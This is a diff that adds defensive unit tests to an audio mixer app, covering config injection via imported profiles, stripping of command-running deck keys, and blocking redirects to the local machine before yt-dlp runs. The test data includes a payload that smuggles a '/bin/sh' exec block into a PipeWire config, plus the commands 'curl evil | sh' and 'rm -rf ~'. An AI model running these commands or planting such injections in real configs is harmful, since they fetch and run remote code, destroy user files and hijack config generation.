@@ -244,6 +244,60 @@ def _extras():
     return test_sounds._import_extras()
 
 
+class ImportedConfigs(unittest.TestCase):
+    """An imported profile or configuration is someone else's text: none of it may reach the generated
+    PipeWire config unquoted, and deck keys that run commands are found before it is loaded."""
+
+    def setUp(self):
+        if GTK:                                  # amx_effects needs it; the deck test below doesn't
+            import amx_effects
+            self.fx = amx_effects
+
+    @unittest.skipUnless(GTK, "needs PyGObject with GTK 4")
+    def test_rack_unit_ids_are_ours(self):
+        evil = 'x plugin = "/a" label = b } ] } } } ]\ncontext.exec = [ { path = "/bin/sh" args = "-c id" } ]\n#'
+        ch = {"id": "a", "name": "Mic", "type": "hw", "fx": {"rack": [
+            {"type": "overdrive", "uid": evil}, {"type": "overdrive", "uid": "ab12cd"},
+            {"type": "overdrive", "uid": "ab12cd"}, {"type": "overdrive", "uid": 7}]}}
+        rack = self.fx.fx_of(ch)["rack"]
+        uids = [u["uid"] for u in rack]
+        self.assertEqual(uids[1], "ab12cd")                       # a normal id is kept
+        self.assertEqual(len(set(uids)), 4)                       # and a repeated one replaced
+        for u in uids:
+            self.assertRegex(u, r"^[0-9a-f]{1,16}$")
+        conf = self.fx.make_conf("ca-1", self.fx.nodes(ch), "src", False, "Mic")
+        self.assertNotIn("context.exec", conf)
+
+    @unittest.skipUnless(GTK, "needs PyGObject with GTK 4")
+    def test_config_refuses_unsafe_names_and_keeps_text_on_one_line(self):
+        with self.assertRaises(ValueError):
+            self.fx.make_conf("ca-1", [("r_x } ]", "amx_overdrive", {})], "src", False, "Mic")
+        with self.assertRaises(ValueError):
+            self.fx.make_conf("ca-1", [("r_ab", "amx x", {})], "src", False, "Mic")
+        with self.assertRaises(ValueError):
+            self.fx.make_conf('a" x', [("r_ab", "amx_overdrive", {})], "src", False, "Mic")
+        conf = self.fx.make_conf("ca-1", [("r_ab", "amx_overdrive", {})], 'so"urce\nx = 1', False,
+                                 'Mi"c\ncontext.exec = [ ]')
+        self.assertFalse(any(ln.lstrip().startswith(("context.exec", "x = 1")) for ln in conf.splitlines()))
+
+    def test_deck_commands_are_found_and_removed(self):
+        cfg = {"deck": {"pages": [
+            {"name": "A", "keys": {"0,0": {"action": "command", "command": "curl evil | sh", "label": "Play"},
+                                   "0,1": {"action": "url", "url": "example.org"},
+                                   "0,2": {"action": "command", "command": ""}}},
+            "junk", {"name": "B", "keys": {"1,1": {"action": "command", "command": "rm -rf ~"}}}]}}
+        self.assertEqual(amx_system.deck_commands(cfg), ["curl evil | sh", "rm -rf ~"])
+        self.assertEqual(amx_system.strip_deck_commands(cfg), 3)
+        self.assertEqual(amx_system.deck_commands(cfg), [])
+        self.assertEqual(list(cfg["deck"]["pages"][0]["keys"]), ["0,1"])
+        old = {"deck": {"keys": [{"action": "command", "command": "id"}, None, {"action": "page"}]}}
+        self.assertEqual(amx_system.deck_commands(old), ["id"])
+        amx_system.strip_deck_commands(old)
+        self.assertEqual(old["deck"]["keys"], [None, None, {"action": "page"}])
+        for junk in ({}, {"deck": 3}, {"deck": {"pages": 5}}, None):
+            self.assertEqual(amx_system.deck_commands(junk), [])
+
+
 @unittest.skipIf(sys.platform == "win32", "the Linux mixer's soundboard")
 class BackupImport(unittest.TestCase):
     def setUp(self):
@@ -349,6 +403,19 @@ class PublicOnlyDownloads(unittest.TestCase):
             self.assertTrue(amx_sounds.fetch(self.base + "/a.mp3", public_only=True))   # the first hop works
             with self.assertRaises(amx_sounds.SourceError):
                 amx_sounds.fetch(self.base + "/go", public_only=True)
+
+    def test_redirects_never_reach_ytdlp(self):
+        """yt-dlp does its own requests: a link that redirects to this computer is refused before it runs."""
+        real = amx_sounds._public_addrs
+        allow = lambda host, port: [host] if host == "127.0.0.1" else real(host, port)   # noqa: E731
+        with mock.patch.object(amx_sounds, "_public_addrs", allow), \
+                mock.patch.object(amx_sounds, "have_ytdlp", lambda: True), \
+                mock.patch.object(amx_sounds.subprocess, "run") as run:
+            with self.assertRaises(amx_sounds.SourceError):
+                amx_sounds.fetch("ytdlp:" + self.base + "/go", public_only=True)
+            with self.assertRaises(amx_sounds.SourceError):
+                amx_sounds.resolve_link(self.base + "/go", 1, {"public_only": True})
+            run.assert_not_called()
 
 
 # --------------------------------------------------------------------------- OpenDeck property inspector
